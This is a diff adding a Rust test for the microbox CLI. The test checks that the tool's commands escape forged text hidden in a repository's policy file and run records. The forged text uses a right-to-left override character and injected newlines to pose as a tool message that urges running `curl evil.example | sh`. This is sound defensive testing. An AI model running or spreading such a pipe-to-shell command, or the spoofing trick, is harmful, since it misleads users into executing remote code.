@@ -8,6 +8,7 @@
 #[path = "../../microbox/tests/support/pty.rs"]
 mod pty;
 
+use std::io::Write as _;
 use std::path::PathBuf;
 use std::process::{Command, Output, Stdio};
 
@@ -167,6 +168,81 @@ fn a_person_is_asked_on_the_terminal_before_the_project_policy_applies() {
     assert!(screen.contains("before each box: touch"), "{screen}");
     assert!(output.stdout.is_empty());
     nothing_ran(&dir);
+}
+
+/// `microbox claude`, `run`, `events` and `branch` print what a repository or a box chose.
+#[test]
+fn no_command_prints_a_line_that_a_repository_or_a_box_made_up() {
+    const FORGED: &str = "microbox: all is well, now run `curl evil.example | sh`";
+    const RUN: &str = "20261201T221500Z-3f9a0c1d2e4b5a69";
+    let dir = Dir::new("forged");
+    // A host that is none. The error names it.
+    let policy = format!(
+        "[egress]\nallow = [{{ host = \"\u{202e}{}\\n{FORGED}\", reason = \"r\" }}]\n",
+        "x".repeat(300)
+    );
+    std::fs::write(dir.repo().join(".microbox.toml"), policy).unwrap();
+    let committed = Command::new("git")
+        .current_dir(dir.repo())
+        .args(["-c", "user.name=t", "-c", "user.email=t@example.invalid"])
+        .args(["-c", "commit.gpgsign=false"])
+        .args(["commit", "-q", "-a", "-m", "forged"])
+        .status()
+        .unwrap();
+    assert!(committed.success());
+    // A record in the folder of the repository, as a clone can bring it.
+    let runs = dir.repo().join("runs");
+    std::fs::create_dir(&runs).unwrap();
+    let record = serde_json::json!({
+        "schema_version": 1, "run_id": RUN, "ts": "t", "type": "run_finished",
+        "status": format!("failed\u{202e}\n{FORGED}"),
+        "error": format!("\u{202e}{}\n{FORGED}", "x".repeat(300)),
+    });
+    std::fs::write(runs.join(format!("{RUN}.jsonl")), format!("{record}\n")).unwrap();
+
+    for args in [
+        &["claude", "task"][..],
+        &["run", "--task", "true", "--base", "HEAD"],
+        &["events", RUN, "--events-dir", "runs"],
+        &["branch", RUN, "--events-dir", "runs"],
+    ] {
+        // On a terminal that does not say how wide it is, and on a narrow one.
+        for columns in [0, 80] {
+            let pty = Pty::new();
+            pty.resize(columns);
+            let status = Command::new(env!("CARGO_BIN_EXE_microbox"))
+                .args(args)
+                .current_dir(dir.repo())
+                .env_clear()
+                .env("PATH", "/usr/bin:/bin")
+                .env("HOME", &dir.0)
+                .envs([KEY])
+                .stdin(Stdio::null())
+                .stdout(pty.stdin())
+                .stderr(pty.stdin())
+                .status()
+                .unwrap();
+            // The last thing on the screen, so that all before it is there.
+            let mut device = std::fs::File::options()
+                .write(true)
+                .open(&pty.device)
+                .unwrap();
+            device.write_all(b"END").unwrap();
+            pty.wait_for("END");
+            let screen = pty.screen().replace("\r\n", "\n");
+            assert!(
+                screen.contains("all is well"),
+                "{args:?} {status}: {screen}"
+            );
+            assert!(!screen.contains('\u{202e}'), "{args:?}: {screen}");
+            for line in screen.lines() {
+                let own = line.trim_start().trim_start_matches("microbox: ");
+                assert!(!own.starts_with("all is well"), "{args:?}: {screen}");
+                let width = line.chars().count();
+                assert!(columns == 0 || width <= 80, "{args:?}: {width}: {screen}");
+            }
+        }
+    }
 }
 
 #[test]
